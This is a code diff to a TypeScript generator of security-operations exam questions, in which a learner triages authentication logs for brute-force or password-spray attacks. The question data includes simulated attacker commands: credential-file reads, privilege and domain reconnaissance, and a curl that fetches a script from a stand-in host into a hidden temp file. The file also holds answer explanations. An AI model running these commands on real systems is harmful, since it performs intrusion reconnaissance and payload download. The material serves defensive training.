@@ -20,6 +20,8 @@ interface Facts {
   targets: string[]; victim: string; fps: Src[]; normals: Src[]; offset: number; level: Level;
 }
 
+/** Admin-looking but routine commands run by a non-compromised user (L2+), so suspicious wording alone does not decide. */
+const LOOKALIKE = { linux: ['sudo systemctl restart nginx', 'id'], windows: ['ipconfig /all', 'whoami'] };
 const ACT = {
   linux: { bad: ['sudo -l', 'cat /etc/passwd', 'crontab -l', 'curl -s http://files-share.test/u.sh -o /tmp/.u', 'id'], good: ['git pull origin main', 'systemctl status nginx', 'df -h', 'tail -n 50 /var/log/nginx/error.log', 'vim /etc/app/app.conf'] },
   windows: { bad: ['whoami /all', 'net group "Domain Admins" /domain', 'nltest /dclist:', 'net user /domain', 'quser'], good: ['OUTLOOK.EXE', 'Teams.exe', 'EXCEL.EXE Q3-forecast.xlsx', 'chrome.exe', 'WINWORD.EXE'] },
@@ -93,7 +95,7 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
   const nNoise = n.int(Math.min(room, Math.max(k.noise[0], 9 - L.length)), Math.min(room, Math.max(k.noise[1], 9 - L.length)));
   for (let i = 0; i < nNoise; i++) {
     const s = fa.normals[i % fa.normals.length];
-    L.push({ t: fa.base + n.int(-40, 40) * MIN + n.int(0, 59) * SEC, seq: seq++, ok: true, user: s.user, ip: s.ip, method: fa.os === 'linux' && n.chance(0.4) ? 'publickey' : 'password', logon: n.pick([2, 3, 3, 10]) });
+    L.push({ t: fa.base + n.int(-40, 40) * MIN + n.int(0, 59) * SEC, seq: seq++, ok: true, user: s.user, ip: s.ip, method: fa.os === 'linux' && n.chance(0.4) ? 'publickey' : 'password', logon: n.pick([3, 3, 10]) });
   }
   L.sort(byTime);
 
@@ -114,7 +116,7 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
   badActs.forEach((a) => { B.push({ t: bt, seq: seq++, user: fa.victim, act: a, bad: true }); bt += n.int(15, 90) * SEC; });
   if (level >= 2) B.push({ t: success - n.int(50, 120) * MIN - n.int(0, 59) * SEC, seq: seq++, user: fa.victim, act: n.pick(acts.good), bad: false });
   // Own seconds for benign rows, so they do not share the base time's seconds (a pattern the bad rows would break).
-  for (let i = 0; i < 3; i++) B.push({ t: fa.base + n.int(-30, 40) * MIN + n.int(0, 59) * SEC, seq: seq++, user: fa.normals[i].user, act: n.pick(acts.good), bad: false });
+  for (let i = 0; i < 3; i++) B.push({ t: fa.base + n.int(-30, 40) * MIN + n.int(0, 59) * SEC, seq: seq++, user: fa.normals[i].user, act: i === 2 && level >= 2 ? n.pick(LOOKALIKE[fa.os].filter((x) => !badActs.includes(x))) : n.pick(acts.good), bad: false });
   B.sort(byTime);
   const fmtT = (x: number) => (off ? iso(x, off) : dt(x));
   const bLines = table(['time', 'host', 'user', 'activity'], B.map((b) => [fmtT(b.t), fa.host, b.user, b.act]));
@@ -145,7 +147,7 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
   // 2. technique
   const spray = fa.variant === 'spray';
   const tOpts: Opt[] = [
-    { id: 'tech-spray', text: 'Password spraying across many accounts', why: spray ? `Correct: ${fa.attacker} tried ${attempts.length} different accounts once each, which stays under lockout thresholds.` : `Spraying tries many accounts a few times each; here one account (${fa.victim}) was tried repeatedly.` },
+    { id: 'tech-spray', text: 'Password spraying across many accounts', why: spray ? `Correct: ${fa.attacker} tried ${attempts.length} different accounts once each, which tends to stay under account-lockout thresholds.` : `Spraying tries many accounts a few times each; here one account (${fa.victim}) was tried repeatedly.` },
     { id: 'tech-brute', text: 'Brute-force guessing against one account', why: spray ? `Brute force hammers one account; here each failure names a different account.` : `Correct: ${attempts.length} rapid failures all name ${fa.victim} before the success.` },
     fa.os === 'windows'
       ? { id: 'tech-pth', text: 'Pass-the-hash with a stolen NTLM hash', why: 'Pass-the-hash produces successful network logons without a run of password failures before them.' }
@@ -165,8 +167,8 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
   const fpUser = fa.fps[0]?.user ?? fa.normals[0].user;
   const aOpts: Opt[] = [
     { id: 'acct-v', text: fa.victim, why: `Correct: the only successful logon from ${fa.attacker} is for ${fa.victim}.` },
-    { id: 'acct-o1', text: others[0], why: spray ? `${others[0]} was targeted by the spray but its attempt failed.` : `${others[0]} logs on from its usual internal address; no attempt from the attacker names it.` },
-    { id: 'acct-o2', text: others[1], why: spray ? `${others[1]} was also tried once and failed.` : `${others[1]} only appears in ordinary internal logons.` },
+    { id: 'acct-o1', text: others[0], why: spray ? `${others[0]} was targeted by the spray but its attempt failed.` : `${others[0]} has only successful logons, none of them from ${fa.attacker}.` },
+    { id: 'acct-o2', text: others[1], why: spray ? `${others[1]} was also tried once and failed.` : `${others[1]} never fails a logon and never signs in from ${fa.attacker}.` },
     { id: 'acct-fp', text: fpUser, why: `${fpUser} signed in from an internal address${fa.fps[0] ? ' after a typo' : ''}, not from the attacking source.` },
   ];
   tasks.push(single({ ...tag, id: 'acct', concept: 'brute-force-success', prompt: `Which account should be treated as compromised?`, options: aOpts, correct: 'acct-v',
@@ -227,7 +229,7 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
     evidence: [ev('A', lineOf((l) => !l.ok || l.ip === fa.attacker))], plausible: fa.fps.length ? ['c-ok'] : undefined }, o));
 
   // 7. post-access activity (multi)
-  const mOpts: Opt[] = B.map((b, i) => ({ id: `b-${i}`, text: `${fmtT(b.t)} ${b.user}: ${b.act}`, why: b.bad ? `Correct: ${b.user} ran \u201c${b.act}\u201d at ${fmtT(b.t)}, after the attacker\u2019s logon at ${hms(success)} UTC.` : b.user === fa.victim ? `${fmtT(b.t)} is before the compromise, so \u201c${b.act}\u201d was the legitimate user.` : `${b.user} is not the compromised account; \u201c${b.act}\u201d is routine activity.` }));
+  const mOpts: Opt[] = B.map((b, i) => ({ id: `b-${i}`, text: `${fmtT(b.t)} ${b.user}: ${b.act}`, why: b.bad ? `Correct: ${b.user} ran \u201c${b.act}\u201d at ${fmtT(b.t)}, after the attacker\u2019s logon at ${hms(success)} UTC.` : b.user === fa.victim ? `${fmtT(b.t)} is before the compromise, so \u201c${b.act}\u201d was the legitimate user.` : `${b.user} is not the compromised account and has no logon from the attacking source, so \u201c${b.act}\u201d is that user\u2019s own activity.` }));
   const correctB = B.flatMap((b, i) => (b.bad ? [`b-${i}`] : []));
   tasks.push(multi({ ...tag, id: 'post', exhibitRefs: ['A', 'B'], concept: off ? 'time-normalization' : 'log-correlation', prompt: `Which entries in Exhibit B are the attacker\u2019s activity after gaining access? Select ${correctB.length}.`, options: mOpts, correct: correctB,
     reason: `The attacker controls ${fa.victim} from ${hms(success)} UTC onward, so ${fa.victim}\u2019s commands after that time are the attacker\u2019s. ${level >= 2 ? `${fa.victim}\u2019s earlier activity is the real user. ` : ''}Other users\u2019 entries are unrelated.`,
@@ -325,7 +327,7 @@ function solve(seg: SolverView): SolverResult {
 }
 
 export const authAttack: PbqTemplate<Facts> = {
-  id: 'siem-auth', version: 3, topic: 'siem', domain: 'Security Operations', name: 'Brute force or password spray, then success',
+  id: 'siem-auth', version: 4, topic: 'siem', domain: 'Security Operations', name: 'Brute force or password spray, then success',
   concepts: ['brute-force-success', 'password-spray', 'false-positive-triage', 'log-correlation', 'time-normalization', 'alert-priority'],
   variants: ['bruteforce-linux', 'bruteforce-windows', 'spray-linux', 'spray-windows'],
   provides: ['compromised-account', 'attacker-ip'], accepts: ['phish-credentials'],
